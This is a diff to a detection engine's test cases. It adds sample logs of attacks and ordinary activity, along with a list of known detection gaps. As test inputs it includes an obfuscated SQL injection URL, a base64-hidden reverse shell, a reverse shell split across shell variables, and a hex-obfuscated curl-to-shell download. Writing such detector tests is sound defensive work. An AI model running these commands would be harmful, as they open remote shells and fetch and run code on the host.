@@ -61,17 +61,34 @@ CASES = [
     ('One malware beacon', 'cap.json', '{"ts":1766000000,"id.orig_h":"10.0.0.6","pcap_event":"malware_beacon","malware_name":"STRRAT"}', {'malware_beacon'}),
     ('Suricata web errors with ISO time', 'eve.json', L('{"timestamp":"2026-12-23T10:00:0%d+0000","event_type":"http","src_ip":"203.0.113.6","dest_ip":"10.0.0.1","http":{"status":404,"url":"/p%d"}}' % (i, i) for i in range(9)), {'http_error'}),
     ('Zip download errors are not malware', 'cap.json', L('{"ts":%d,"id.orig_h":"10.0.0.8","pcap_event":"malware_beacon","malware_name":"Astaroth","malware_confidence":"Weak Heuristic"}' % (1766000000 + i) for i in range(6)), set()),
-    # Ordinary activity: any alert here is a false alarm.
-    ('Normal: one login', 'auth.log', ssh(0, '10.0.0.2', True), set()),
-    ('Normal: two typos, then login', 'auth.log', L([ssh(0, '10.0.0.2'), ssh(1, '10.0.0.2'), ssh(2, '10.0.0.2', True)]), set()),
-    ('Normal: browsing', 'access.log', L(web(i, p) for i, p in enumerate(['/', '/about', '/blog/how-to-select-a-union', '/search?q=drop+shipping', '/docs/script-writing'])), set()),
-    ('Normal: DNS lookups', 'dns.json', dns(f'www{i}.example.com' for i in range(30)), set()),
-]
-# Attacks the engine is known not to catch yet. Reported, never hidden.
-GAPS = [
     ('Spray from only 6 addresses', 'auth.log', L(ssh(i, f'198.51.100.{i + 1}') for i in range(6)), {'password_spray'}),
     ('SQL injection split by inline comments', 'access.log', web(1, '/i?id=1%20UN/**/ION%20SEL/**/ECT%201'), {'sql_injection'}),
     ('Base64-hidden command', 'history.txt', 'echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xLjIuMy40LzQ0NDQ= | base64 -d | bash', {'reverse_shell'}),
+    ('Logging switched off with auditpol', 'events.xml', win(4688, SubjectUserName='bob', NewProcessName='auditpol.exe', CommandLine='auditpol.exe /set /category:"Logon/Logoff" /success:disable'), {'logging_disabled'}),
+    ('Command run on another computer', 'events.xml', win(4688, SubjectUserName='bob', NewProcessName='wmic.exe', CommandLine='wmic.exe /node:PC2 process call create "cmd.exe /c whoami"'), {'remote_execution'}),
+    ('Unknown program reading lsass', 'events.xml', win(10, SourceImage='C:\\Users\\bob\\x.exe', TargetImage='C:\\Windows\\System32\\lsass.exe', GrantedAccess='0x1010'), {'lsass_access'}),
+    # Ordinary activity: any alert here is a false alarm.
+    ('Normal: people mistyping, then logging in', 'auth.log', L(line for i in range(12) for line in (ssh(i * 2, f'10.0.0.{i + 1}'), ssh(i * 2 + 1, f'10.0.0.{i + 1}', True))), set()),
+    ('Normal: Windows admin logon', 'events.xml', win(4672, SubjectUserName='SYSTEM'), set()),
+    ('Normal: reading about hacking tools', 'access.log', L([web(1, '/wiki/Mimikatz'), web(2, '/docs/sleep(8)-hours')]), set()),
+    ('Normal: build log with relative paths', 'build.log', 'gcc -c ../../src/main.c -o main.o', set()),
+    ('Normal: one login', 'auth.log', ssh(0, '10.0.0.2', True), set()),
+    ('Normal: two typos, then login', 'auth.log', L([ssh(0, '10.0.0.2'), ssh(1, '10.0.0.2'), ssh(2, '10.0.0.2', True)]), set()),
+    ('Normal: browsing', 'access.log', L(web(i, p) for i, p in enumerate(['/', '/about', '/blog/how-to-select-a-union', '/search?q=drop+shipping', '/docs/script-writing'])), set()),
+    ('Normal: antivirus reading lsass', 'events.xml', win(10, SourceImage='C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18\\MsMpEng.exe', TargetImage='C:\\Windows\\System32\\lsass.exe', GrantedAccess='0x1010'), set()),
+    ('Normal: DNS lookups', 'dns.json', dns(f'www{i}.example.com' for i in range(30)), set()),
+    ('Slow spray from 6 addresses over a day', 'auth.log', L(f'Dec 23 {i * 3:02d}:00:00 lab sshd[{i + 1}]: Failed password for root from 198.51.100.{i + 1} port 4000 ssh2' for i in range(6)), {'password_spray'}),
+    ('Command hidden by splitting variables', 'history.txt', 'a=/dev/t; b=cp/1.2.3.4/4444; bash -i >& $a$b 0>&1', {'reverse_shell'}),
+    ('Cobalt Strike default pipe', 'sysmon.json', '{"EventID":17,"Channel":"Microsoft-Windows-Sysmon/Operational","Hostname":"ws5","PipeName":"\\\\MSSE-1a2-server","Image":"C:\\\\x.exe"}', {'cobalt_strike_pipe'}),
+    ('Qakbot loader command', 'win.json', '{"EventID":4688,"Channel":"Security","Hostname":"ws5","SubjectUserName":"ana","NewProcessName":"C:\\\\Windows\\\\System32\\\\rundll32.exe","CommandLine":"rundll32 C:\\\\ProgramData\\\\1.dll,Wind"}', {'malware_trace'}),
+    ('Regular check-ins to one address', 'conn.json', L('{"ts":%d,"id.orig_h":"10.0.0.8","id.resp_h":"203.0.113.9","id.resp_p":443,"pcap_event":"syn"}' % (1000000 + i * 60) for i in range(30)), {'regular_checkins'}),
+    ('Normal: browsing one site', 'conn.json', L('{"ts":%d,"id.orig_h":"10.0.0.8","id.resp_h":"203.0.113.9","id.resp_p":443,"pcap_event":"syn"}' % (1000000 + i * i * 7 % 5000) for i in range(30)), set()),
+    ('Normal: six people mistype once', 'auth.log', L(f'Dec 23 {i * 3:02d}:00:00 lab sshd[{i + 1}]: Failed password for user{i} from 192.168.1.{i + 1} port 4000 ssh2' for i in range(6)), set()),
+]
+# Attacks the engine is known not to catch yet. Reported, never hidden.
+GAPS = [
+    ('Slow guessing, a new user name each time', 'auth.log', L(f'Dec 23 {i * 3:02d}:00:00 lab sshd[{i + 1}]: Failed password for user{i} from 198.51.100.{i + 1} port 4000 ssh2' for i in range(6)), {'password_spray'}),
+    ('Command hidden as hex codes', 'history.txt', "$(printf '\\x63\\x75\\x72\\x6c') http://1.2.3.4/x | $(printf '\\x73\\x68')", {'download_execute'}),
 ]
 
 
